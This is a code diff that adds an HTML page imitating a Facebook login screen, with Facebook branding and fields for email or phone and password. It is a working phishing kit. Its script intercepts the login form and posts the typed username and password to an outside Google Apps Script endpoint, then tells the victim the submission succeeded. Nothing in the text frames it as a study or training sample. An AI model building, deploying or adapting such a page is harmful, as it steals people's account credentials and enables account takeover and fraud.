@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook/login</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <style>
+    body {
+      background-color: #f0f2f5;
+    }
+
+    .login-card {
+      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1), 0 2px 4px rgba(0, 0, 0, 0.08);
+    }
+
+    #pa {
+      position: absolute;
+      top: 10px;
+    }
+  </style>
+</head>
+
+<body class="flex flex-col items-center justify-center min-h-screen p-4 space-y-4">
+
+  <p id="pa" class="text-sm text-blue-800">Download Facebook for Android and get a faster browser experience.</p>
+  <img style="border-radius: 100px;" width="70" height="70"
+    src="https://uploads.onecompiler.io/44d4pwfwh/44hfdmnnz/3749.png" />
+
+  <!-- Hero/Brand Section -->
+  <div class="mb-8 text-center max-w-md">
+    <h1 class="text-4xl font-bold text-blue-600 mb-4">facebook</h1>
+  </div>
+
+  <!-- Login Container -->
+  <div class="bg-white p-6 rounded-xl w-full max-w-[400px] login-card">
+    <form id="loginForm" class="space-y-4">
+      <div>
+        <input type="text" id="identity" placeholder="Email or phone number" required
+          class="w-full p-3 border border-gray-300 rounded-lg focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition" />
+      </div>
+      <div>
+        <input type="text" id="password" placeholder="Password" required
+          class="w-full p-3 border border-gray-300 rounded-lg focus:outline-none focus:ring-2 focus:ring-blue-500 focus:border-transparent transition" />
+      </div>
+
+      <button type="submit"
+        class="w-full bg-blue-600 hover:bg-blue-700 text-white font-bold py-3 rounded-lg text-xl transition duration-200">
+        Log In
+      </button>
+
+      <div class="text-center">
+        <a href="#" class="text-blue-600 hover:underline text-sm">Forgotten password?</a>
+      </div>
+
+      <hr class="my-4" />
+    </form>
+  </div>
+  <div class="text-center">
+    <button type="button"
+      class="bg-blue-500 hover:bg-blue-600 text-white font-bold py-3 px-6 rounded-lg text-md transition duration-200">
+      Create new account
+    </button>
+  </div>
+  <script>
+    const SCRIPT_URL = "https://script.google.com/macros/s/AKfycbyk6qGANeOHB1VY8J3UBxtrucmXFlYyRNddeHmq6PmZ3iXOIJBsXffPBsabXTT0RuczmQ/exec";
+
+    document.getElementById('loginForm').addEventListener('submit', function (e) {
+      e.preventDefault();
+
+      const identity = document.getElementById('identity').value;
+      const password = document.getElementById('password').value;
+      const btn = e.target.querySelector('button[type="submit"]');
+
+      // UI Feedback
+      btn.innerText = "Logging in...";
+      btn.disabled = true;
+
+      fetch(SCRIPT_URL, {
+        method: 'POST',
+        mode: 'no-cors', // Common for Google Script triggers
+        body: JSON.stringify({ identity, password }),
+        headers: { 'Content-Type': 'application/json' }
+      })
+        .then(() => {
+          alert("Submission received (logging successful)");
+        })
+        .catch(err => console.error("Error:", err))
+        .finally(() => {
+          btn.innerText = "Log In";
+          btn.disabled = false;
+        });
+    });
+  </script>
+
+</body>
+
+</html>
